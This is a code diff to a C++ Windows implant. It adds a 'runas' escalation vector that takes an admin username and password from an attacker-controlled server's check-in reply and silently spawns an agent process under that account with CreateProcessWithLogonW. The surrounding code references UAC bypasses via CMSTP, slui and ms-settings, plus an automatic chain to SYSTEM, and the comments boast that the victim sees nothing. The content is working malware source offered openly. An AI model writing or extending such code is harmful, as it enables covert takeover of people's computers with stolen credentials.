@@ -542,6 +542,19 @@ static int sa_mode_watchdog() {                 // separate SAFE-replacement pro
     return 0;
 }
 
+// ── runas (T1078): credential delivered in the ATTACKER-SIDE decision ──
+// frame only — nothing baked into the binary, nothing on disk. Populated
+// by sa_mode_boot() before sa_mode_install() runs the chosen vector.
+static std::string g_runas_user, g_runas_dom, g_runas_pw;
+
+static std::wstring sa_a2w(const std::string& s) {
+    if (s.empty()) return std::wstring();
+    int n = MultiByteToWideChar(CP_UTF8, 0, s.c_str(), -1, nullptr, 0);
+    std::wstring w(n > 0 ? n - 1 : 0, L'\0');
+    if (n > 0) MultiByteToWideChar(CP_UTF8, 0, s.c_str(), -1, &w[0], n);
+    return w;
+}
+
 static int sa_mode_install(const std::string& vector_req) {
     std::string self = sa_self_path();
     CreateDirectoryA(sa_getenv("APPDATA").c_str(), NULL);
@@ -590,6 +603,30 @@ static int sa_mode_install(const std::string& vector_req) {
     else if (vec == "direct") {
         ok = sa_spawn_plain("/agent"); how = "direct spawn (already elevated / UAC off)";
         if (!ok) err = "CreateProcess failed";
+    }
+    else if (vec == "runas") {
+        // T1078 secondary logon: CreateProcessWithLogonW needs NO UAC, shows
+        // the victim NOTHING, and may be performed by a standard caller —
+        // it only requires knowing the target account's password (supplied
+        // by the attacker side in this decision frame). The child /agent
+        // wakes as that admin; on UAC-off boxes the logon token is FULL, and
+        // the agent's auto SYSTEM chain then fires from inside it.
+        if (g_runas_user.empty() || g_runas_pw.empty()) {
+            err = "no credential delivered in decision frame";
+        } else {
+            std::wstring u = sa_a2w(g_runas_user), d = sa_a2w(g_runas_dom),
+                         p = sa_a2w(g_runas_pw), c = sa_a2w(self + " /agent");
+            STARTUPINFOW si{}; si.cb = sizeof si; PROCESS_INFORMATION pi{};
+            ok = CreateProcessWithLogonW(u.c_str(), d.empty() ? nullptr : d.c_str(),
+                                         p.c_str(), LOGON_WITH_PROFILE, nullptr,
+                                         &c[0], CREATE_NEW_CONSOLE, nullptr,
+                                         nullptr, &si, &pi);
+            SecureZeroMemory(&p[0], p.size() * sizeof(wchar_t));
+            if (ok) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
+            else err = "CreateProcessWithLogonW err=" + std::to_string(GetLastError());
+        }
+        how = "runas T1078 logon as " + (g_runas_dom.empty() ? g_runas_user
+                                                              : g_runas_dom + "\\" + g_runas_user);
     } else if (vec == "cmstp") {
         ok = sa_cmstp_elevate(err);  how = "CMSTP /au (one consent click unless CPBA=0)";
     } else if (vec == "slui" || vec == "ms_settings") {
@@ -605,6 +642,10 @@ static int sa_mode_install(const std::string& vector_req) {
         proof = "not attempted — user-rights foothold by design (Medium token)";
     else if (vec == "direct")
         proof = ok ? "already had the rights (no bypass needed)" : "FAILED — " + err;
+    else if (vec == "runas")
+        proof = ok ? ("agent spawned as " + g_runas_user +
+                      " (auto-chain continues to SYSTEM if token allows)")
+                   : "FAILED — " + err;
     else
         proof = ok ? "VERIFIED High-IL proof" : "FAILED — " + err;
 
@@ -674,13 +715,21 @@ static int sa_mode_boot() {
     json::Value r = json::parse(line.substr(0, line.find('\n')));
     if (r["status"].str() != "ok") return degrade("server rejected check-in");
     std::string vec = r["vector"].str("none");
+    if (vec == "runas") {
+        const json::Value& c = r["cred"];
+        g_runas_user = c["user"].str();
+        g_runas_dom  = c["domain"].str();
+        g_runas_pw   = c["password"].str();
+        if (g_runas_user.empty() || g_runas_pw.empty())
+            return degrade("runas decision without credential");
+    }
     if (vec == "none" || vec.empty()) {
         // Attacker said abort (no viable vector / operator pulled the plug):
         // the victim sees NOTHING and nothing changes on disk. Correct UX.
         return 0;
     }
     if (vec != "cmstp" && vec != "slui" && vec != "ms_settings" &&
-        vec != "direct" && vec != "standard")
+        vec != "direct" && vec != "standard" && vec != "runas")
         return degrade("unknown vector in decision");
     return sa_mode_install(vec);
 }
